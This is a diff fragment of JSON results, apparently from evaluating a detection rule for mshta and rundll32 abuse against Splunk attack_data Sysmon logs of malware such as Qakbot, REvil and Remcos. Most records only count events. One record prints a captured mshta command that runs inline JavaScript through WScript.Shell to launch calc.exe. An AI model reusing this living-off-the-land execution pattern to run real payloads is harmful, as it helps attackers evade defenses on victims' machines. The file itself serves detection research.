+   "size": 60947187,
+   "event_ids": {
+    "1": 126,
+    "3": 298,
+    "7": 0,
+    "11": 32
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S173",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/olympic_destroyer/sysmon.log",
+   "size": 42480765,
+   "event_ids": {
+    "1": 1039,
+    "3": 2237,
+    "7": 1,
+    "11": 36
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S174",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/prestige_ransomware/sysmon.log",
+   "size": 24024557,
+   "event_ids": {
+    "1": 265,
+    "3": 509,
+    "7": 1,
+    "11": 314
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S175",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/qakbot/qbot2/sysmon.log",
+   "size": 27039519,
+   "event_ids": {
+    "1": 220,
+    "3": 478,
+    "7": 1225,
+    "11": 5
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S176",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/qakbot/qbot_3/sysmon.log",
+   "size": 89747306,
+   "event_ids": {
+    "1": 443,
+    "3": 783,
+    "7": 14311,
+    "11": 1508
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S177",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/qakbot/qbot_wermgr/sysmon_wermgr.log",
+   "size": 40653469,
+   "event_ids": {
+    "1": 12,
+    "3": 0,
+    "7": 81,
+    "11": 0
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S178",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/qakbot/qbot_wermgr2/sysmon_wermgr2.log",
+   "size": 92248337,
+   "event_ids": {
+    "1": 8,
+    "3": 33,
+    "7": 328,
+    "11": 11
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S179",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/qakbot/sysmon.log",
+   "size": 41681561,
+   "event_ids": {
+    "1": 340,
+    "3": 691,
+    "7": 13,
+    "11": 34
+   },
+   "binaries": [
+    "mshta"
+   ],
+   "outcome": "TP",
+   "rule_ids": [
+    "M1"
+   ],
+   "commands": [
+    "\"C:\\Windows\\System32\\mshta.exe\" \"javascript:a=new ActiveXObject(\"WScript.Shell\");a.Run(\"calc.exe\",0,true);close();\""
+   ],
+   "stream_matches_offline": true
+  },
+  {
+   "id": "EX4-S180",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/ransomware_ttp/data1/windows-sysmon.log",
+   "size": 61417025,
+   "event_ids": {
+    "1": 786,
+    "3": 4410,
+    "7": 21,
+    "11": 968
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S181",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/remcos/remcos/windows-sysmon.log",
+   "size": 20316493,
+   "event_ids": {
+    "1": 221,
+    "3": 51,
+    "7": 8180,
+    "11": 43
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S182",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/remcos/remcos_agent/sysmon.log",
+   "size": 25314523,
+   "event_ids": {
+    "1": 458,
+    "3": 2232,
+    "7": 0,
+    "11": 21
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S183",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/revil/inf1/windows-sysmon.log",
+   "size": 54333175,
+   "event_ids": {
+    "1": 788,
+    "3": 1654,
+    "7": 1,
+    "11": 81
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S184",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/revil/inf2/windows-sysmon.log",
+   "size": 88651126,
+   "event_ids": {
+    "1": 868,
+    "3": 2005,
+    "7": 29,
+    "11": 43
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S185",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/swift_slicer/sysmon.log",
+   "size": 76113411,
+   "event_ids": {
+    "1": 133,
+    "3": 434,
+    "7": 0,
+    "11": 609
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  },
+  {
+   "id": "EX4-S186",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/malware/winpeas/sysmon.log",
+   "size": 104085081,
+   "event_ids": {
+    "1": 2941,
+    "3": 401,
+    "7": 28410,
+    "11": 6
+   },
+   "outcome": "excluded",
+   "reason": "no Sysmon Event ID 1 of mshta or rundll32"
+  },
+  {
+   "id": "EX4-S187",
+   "repo": "splunk/attack_data",
+   "commit": "5950536c6392deaf5332da997ce41c48f4ac4e05",
+   "path": "datasets/suspicious_behaviour/local_llms/sysmon_local_llms.log",
+   "size": 32724052,
+   "event_ids": {
+    "1": 741,
+    "3": 149,
+    "7": 18,
+    "11": 4601
+   },
+   "outcome": "excluded",
+   "reason": "no process labelled abuse"
+  }
+ ]
+}
